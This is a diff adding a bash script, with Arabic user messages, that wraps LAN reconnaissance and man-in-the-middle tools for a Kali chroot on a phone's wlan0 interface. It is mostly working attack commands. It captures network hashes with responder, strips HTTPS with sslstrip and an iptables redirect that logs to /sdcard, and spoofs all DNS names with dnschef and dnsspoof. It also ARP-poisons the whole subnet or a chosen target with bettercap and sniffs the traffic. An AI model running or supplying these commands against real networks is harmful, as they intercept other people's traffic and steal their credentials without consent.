@@ -1,0 +1,34 @@
+#!/bin/bash
+# lan - internal-network (LAN) recon + MITM helpers over the managed wlan0 connection.
+# Auto-detects the current /24 from wlan0. Runs inside the Kali chroot (root).
+IF=wlan0
+net() { ip -o -4 addr show $IF 2>/dev/null | awk '{print $4}' | head -1 | sed 's#\.[0-9]*/#.0/#'; }
+
+case "$1" in
+  scan)   exec arp-scan -I $IF --localnet ;;
+  map)    N=$(net); echo "مسح $N ..."; exec nmap -sn "$N" ;;
+  disc)   N=$(net); exec netdiscover -i $IF -r "$N" ;;
+  sniff)  exec tcpdump -i $IF -n -e -l ;;
+  hashes) exec responder -I $IF ;;
+  dns)    exec dnsspoof -i $IF ;;
+  ngrep)  if [ -n "$2" ]; then exec ngrep -d $IF -q -W byline "$2"; else exec ngrep -d $IF -q -W byline; fi ;;
+  images) exec driftnet -i $IF ;;
+  sslstrip)
+    iptables-legacy -t nat -A PREROUTING -i $IF -p tcp --dport 80 -j REDIRECT --to-port 10000 2>/dev/null
+    trap 'iptables-legacy -t nat -D PREROUTING -i '"$IF"' -p tcp --dport 80 -j REDIRECT --to-port 10000 2>/dev/null' EXIT INT TERM
+    echo "sslstrip على المنفذ 10000 (شغّل MITM بـbettercap أولاً). السجل: /sdcard/sslstrip.log. «إيقاف» للتوقف."
+    sslstrip -l 10000 -w /sdcard/sslstrip.log ;;
+  dnschef)
+    FAKE="$2"; [ -z "$FAKE" ] && FAKE=$(ip -o -4 addr show $IF 2>/dev/null | awk '{print $4}' | head -1 | cut -d/ -f1)
+    echo "dnschef: كل الأسماء → $FAKE (شغّل MITM لتوجيه DNS إلينا). «إيقاف» للتوقف."
+    exec dnschef --interface 0.0.0.0 --fakeip "$FAKE" ;;
+  mitm)
+    T="$2"
+    echo "bettercap على $IF — recon + arp.spoof + تنصّت. «إيقاف» للتوقف."
+    if [ -n "$T" ]; then
+      exec bettercap -iface $IF -eval "set arp.spoof.fullduplex true; set arp.spoof.targets $T; arp.spoof on; net.probe on; net.sniff on"
+    else
+      exec bettercap -iface $IF -eval "set arp.spoof.fullduplex true; arp.spoof on; net.probe on; net.sniff on"
+    fi ;;
+  *) echo "usage: lan {scan|map|disc|sniff|hashes|dns|mitm [target]}" ;;
+esac
